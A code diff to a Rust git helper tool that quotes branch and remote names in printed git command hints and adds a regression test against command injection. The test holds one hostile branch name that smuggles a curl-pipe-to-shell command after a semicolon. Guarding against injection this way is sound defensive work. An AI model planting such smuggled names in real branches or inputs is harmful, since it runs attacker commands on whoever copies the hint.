@@ -164,8 +164,9 @@ async fn tidy(
                 format!("removed the remote {gone}, which no branch uses")
             }
             cleanup::ForkRemote::NotOurs(kept) => format!(
-                "kept the remote {kept}: no branch uses it, but gea did not add it; \
-                 `git remote remove {kept}` if you no longer need it"
+                "kept the remote {kept}: no branch uses it, but gea did not add it; `{}` if you \
+                 no longer need it",
+                support::git_hint(&["remote", "remove", &kept])
             ),
         };
         support::note(term, &defang_line(&said));
@@ -226,13 +227,14 @@ fn fork_slug(found: &common::Found) -> Option<RepoSlug> {
 
 /// Why the local branch was kept, as the error `pr clean` exits with.
 fn kept(branch: &str, why: &KeptBecause, n: i64) -> Error {
+    let delete = defang_line(&support::git_hint(&["branch", "-D", branch]));
     let branch = defang_line(branch);
     let (state, message) = match why {
         KeptBecause::Unpushed => (
             "has commits the pull request does not",
             format!(
                 "local branch {branch} has commits that are not in #{n}, so nothing was deleted; \
-                 push them somewhere first, or delete it anyway with `git branch -D {branch}`"
+                 push them somewhere first, or delete it anyway with `{delete}`"
             ),
         ),
         KeptBecause::HeadUnavailable => (
@@ -434,6 +436,20 @@ mod tests {
         assert!(!deleted(&git, "wip"), "it tracks origin/wip, not topic");
         // By name it is the head's whatever it tracks, and by commit with no upstream it is a
         // renamed copy: both are still pruned (the tests above and below).
+    }
+
+    /// Bug this prevents: a hostile branch name printed into a `git branch -D` hint as it was,
+    /// which runs whatever follows the `;` when copied. Every name in a printed git command is
+    /// quoted.
+    #[test]
+    fn printed_git_commands_quote_hostile_names() {
+        let evil = "x;curl${IFS}e|sh";
+        let render = |e: &Error| {
+            gitea_core::error::render::render(e, gitea_core::error::render::Color::Never)
+        };
+        let said = render(&kept(evil, &KeptBecause::Unpushed, 7));
+        assert!(said.contains("git branch -D 'x;curl${IFS}e|sh'"), "{said}");
+        assert!(!said.contains("-D x;"), "{said}");
     }
 
     /// Bug this prevents: on the merged branch, with the base checked out in another worktree,
